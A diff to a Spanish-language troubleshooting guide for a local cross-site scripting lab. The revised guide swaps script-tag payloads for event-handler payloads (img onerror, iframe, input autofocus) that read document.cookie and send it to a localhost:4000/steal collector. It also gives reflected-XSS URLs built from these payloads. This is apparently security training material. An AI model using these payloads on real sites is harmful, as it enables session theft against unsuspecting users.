@@ -13,22 +13,27 @@ lsof -i :3000 -i :4000 | grep LISTEN
 
 ### Causa 2: Payload con error de sintaxis
 
-#### ❌ INCORRECTO (comillas mal escapadas):
+**IMPORTANTE:** Los tags `<script>` NO funcionan en este lab porque usa `innerHTML`.
+
+#### ✅ PAYLOADS CORRECTOS:
 ```html
+<!-- Opción 1: Image con onerror (recomendado) -->
 <img src=x onerror="fetch('http://localhost:4000/steal?c='+document.cookie)">
-```
-**Error:** `Uncaught SyntaxError: missing ) after argument list`
 
-#### ✅ CORRECTO:
-```html
-<!-- Opción 1: Usar <script> -->
-<script>fetch('http://localhost:4000/steal?c='+document.cookie)</script>
-
-<!-- Opción 2: Template literals -->
+<!-- Opción 2: Template literals (más limpio) -->
 <img src=x onerror=fetch(`http://localhost:4000/steal?c=${document.cookie}`)>
 
-<!-- Opción 3: POST completo -->
-<script>fetch('http://localhost:4000/steal',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({cookie:document.cookie})})</script>
+<!-- Opción 3: Iframe con javascript: -->
+<iframe src="javascript:fetch('http://localhost:4000/steal?c='+document.cookie)">
+
+<!-- Opción 4: Input con autofocus -->
+<input autofocus onfocus="fetch('http://localhost:4000/steal?c='+document.cookie)">
+```
+
+#### ❌ NO FUNCIONAN (innerHTML bloquea <script>):
+```html
+<script>alert(1)</script>
+<script>fetch(...)</script>
 ```
 
 ### Causa 3: No estás logueado
@@ -60,7 +65,7 @@ El XSS funciona, pero no hay cookie para robar.
 
 #### Payload recomendado para comentarios:
 ```html
-<script>fetch('http://localhost:4000/steal',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({cookie:document.cookie,url:window.location.href})})</script>
+<img src=x onerror="fetch('http://localhost:4000/steal?c='+document.cookie)">
 ```
 
 ### Reflected XSS - URL
@@ -68,9 +73,9 @@ El XSS funciona, pero no hay cookie para robar.
 #### Problema: Error de sintaxis
 **Causa:** Comillas mal escapadas en la URL.
 
-**Solución:** Usa template literals:
+**Solución:** Usa event handlers:
 ```
-http://localhost:3000/error?message=<script>fetch(`http://localhost:4000/steal?c=${document.cookie}`)</script>
+http://localhost:3000/error?message=<img src=x onerror="fetch('http://localhost:4000/steal?c='+document.cookie)">
 ```
 
 ### Reflected XSS - Búsqueda
@@ -80,7 +85,7 @@ http://localhost:3000/error?message=<script>fetch(`http://localhost:4000/steal?c
 
 **Pasos correctos:**
 1. Ve al tab "Búsqueda"
-2. Escribe el payload: `<script>alert(1)</script>`
+2. Escribe el payload: `<img src=x onerror=alert(1)>`
 3. Presiona "Buscar"
 4. El XSS se ejecuta en los resultados
 
